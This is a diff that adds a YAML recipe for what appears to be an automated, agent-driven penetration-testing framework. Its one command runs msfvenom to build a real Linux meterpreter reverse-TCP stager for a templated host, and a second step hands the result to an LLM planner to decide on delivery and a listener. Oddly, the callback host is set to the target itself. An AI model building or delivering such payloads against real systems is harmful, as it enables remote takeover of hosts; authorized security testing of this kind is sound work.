@@ -1,0 +1,30 @@
+id: payload-elf-stager-build
+match:
+  goal_type: exploit
+  asset_type: host
+  prior_state:
+    - target-authorization-confirmed
+    - payload-requirements-recorded
+notes: "Executes the payload-generation mechanism for authorized host {host}: builds a real linux/x64 reverse-TCP meterpreter stager with msfvenom, then records its size, SHA-256 and ELF magic. The artifact is never executed by this recipe; every msfvenom call is guard-gated."
+steps:
+  - tool: bash
+    params:
+      command: |
+        out=/tmp/forge-stager-probe.elf
+        rm -f "$out"
+        msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST={host} LPORT=4444 -f elf -o "$out" >/tmp/forge-msfvenom.log 2>&1
+        test -s "$out" || { echo "payload generation failed:"; tail -20 /tmp/forge-msfvenom.log; exit 1; }
+        echo "path=$out"
+        echo "size=$(wc -c < "$out") bytes"
+        echo "sha256=$(sha256sum "$out" | cut -d' ' -f1)"
+        echo "magic=$(head -c 4 "$out" | od -An -tx1 | tr -d ' \n')"
+    needs_llm: false
+    timeout_seconds: 180
+    continue_on_error: false
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Review the generated stager for {host} and decide whether delivery and a handler are authorized. This recipe never executes the payload.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
